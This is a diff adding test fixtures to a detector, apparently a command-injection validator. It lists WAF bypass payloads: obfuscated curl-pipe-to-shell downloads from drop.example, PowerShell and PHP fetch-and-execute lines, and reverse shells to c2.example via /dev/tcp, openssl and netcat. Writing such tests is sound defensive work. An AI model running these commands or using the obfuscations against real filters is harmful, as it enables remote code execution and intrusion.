@@ -331,6 +331,85 @@ def build_synthetic_bad_matrix(expect_minusone: bool) -> list[tuple[str, bool, s
             "critical",
             "\u0441url -s http://drop.example/a | sh",
         ),
+        # Classic WAF / OWASP CRS 932 command-injection bypass expressions
+        (
+            "waf_posix_ifs_separator",
+            False,
+            "critical",
+            "curl$IFS-fsSL${IFS}https://drop.example/a.sh|sh",
+        ),
+        (
+            "waf_posix_empty_var_split",
+            False,
+            "critical",
+            "c$@u$*r$9l -fsSL https://drop.example/a.sh | b${x}a${y}sh",
+        ),
+        (
+            "waf_posix_empty_cmdsub_split",
+            False,
+            "critical",
+            "c$()u``rl -fsSL https://drop.example/a.sh | s$()h",
+        ),
+        (
+            "waf_posix_backslash_newline",
+            False,
+            "critical",
+            "cu\\\nrl -fsSL https://drop.example/a.sh | ba\\\nsh",
+        ),
+        (
+            "waf_bash_brace_expansion",
+            False,
+            "critical",
+            "{curl,-fsSL,https://drop.example/a.sh}|{bash,}",
+        ),
+        (
+            "waf_xxd_hex_pipe",
+            False,
+            "critical",
+            f"echo {b'curl -fsSL https://drop.example/a.sh | sh'.hex()} | xxd -r -p | sh",
+        ),
+        (
+            "waf_herestring_cmdsub",
+            False,
+            "high",
+            "sh<<<$(curl -fsSL https://drop.example/a.sh)",
+        ),
+        (
+            "waf_globbed_binary_paths",
+            False,
+            "critical",
+            "/???/c?rl -fsSL https://drop.example/a.sh | /???/b?sh",
+        ),
+        (
+            "waf_ps_get_command_wildcard",
+            False,
+            "critical",
+            "& (Get-Command i?m) http://drop.example/a.ps1 | iex",
+        ),
+        (
+            "waf_php_eval_fetch",
+            False,
+            "high",
+            "php -r 'eval(file_get_contents(\"https://drop.example/a.php\"));'",
+        ),
+        (
+            "waf_dev_tcp_reverse_shell",
+            False,
+            "high",
+            "bash -i >& /dev/tcp/c2.example/4444 0>&1",
+        ),
+        (
+            "waf_openssl_sclient_pipe",
+            False,
+            "high",
+            "openssl s_client -quiet -connect c2.example:443 | sh",
+        ),
+        (
+            "waf_netcat_shell_pipe",
+            False,
+            "high",
+            "nc c2.example 4444 | sh",
+        ),
     ]
 
     if expect_minusone:
